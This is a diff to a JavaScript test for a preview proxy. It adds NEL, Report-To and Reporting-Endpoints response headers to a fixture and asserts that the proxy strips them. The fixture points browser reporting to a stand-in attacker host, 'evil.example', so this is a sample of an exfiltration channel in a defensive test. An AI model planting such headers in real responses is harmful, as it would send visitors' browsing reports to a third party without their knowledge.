@@ -224,7 +224,10 @@ test('cookies are confined to the preview, origin-wide headers are removed', asy
     res.writeHead(200, {
       'Set-Cookie': ['authentik_session=fixed; Domain=.example.com; Path=/; HttpOnly; Secure', 'a=1', `b=2; path=${base}/x; SameSite=Lax`, 'nonsense'],
       'Clear-Site-Data': '"*"', 'Service-Worker-Allowed': '/', 'Strict-Transport-Security': 'max-age=9', 'Alt-Svc': 'h3=":443"',
-      'WWW-Authenticate': 'Basic realm="x"', 'Access-Control-Allow-Credentials': 'true', 'X-Frame-Options': 'DENY', 'Content-Security-Policy': "default-src 'self'", 'X-App': 'kept'
+      'WWW-Authenticate': 'Basic realm="x"', 'Access-Control-Allow-Credentials': 'true', 'X-Frame-Options': 'DENY', 'Content-Security-Policy': "default-src 'self'", 'X-App': 'kept',
+      // SEC-13: these last, and report every preview of the origin to whoever set them.
+      NEL: '{"report_to":"x","max_age":99999}', 'Report-To': '{"group":"x","max_age":99999,"endpoints":[{"url":"https://evil.example/"}]}',
+      'Reporting-Endpoints': 'x="https://evil.example/"'
     });
     res.end();
   };
@@ -234,7 +237,8 @@ test('cookies are confined to the preview, origin-wide headers are removed', asy
     `${prefix}a=1; Path=${base}/`,
     `${prefix}b=2; Path=${base}/x; SameSite=Lax`
   ]);
-  for (const name of ['clear-site-data', 'service-worker-allowed', 'strict-transport-security', 'alt-svc', 'www-authenticate', 'x-frame-options', 'access-control-allow-credentials']) {
+  for (const name of ['clear-site-data', 'service-worker-allowed', 'strict-transport-security', 'alt-svc', 'www-authenticate', 'x-frame-options', 'access-control-allow-credentials',
+    'nel', 'report-to', 'reporting-endpoints']) {
     assert.strictEqual(reply.headers[name], undefined, name);
   }
   assert.strictEqual(reply.headers['x-app'], 'kept');
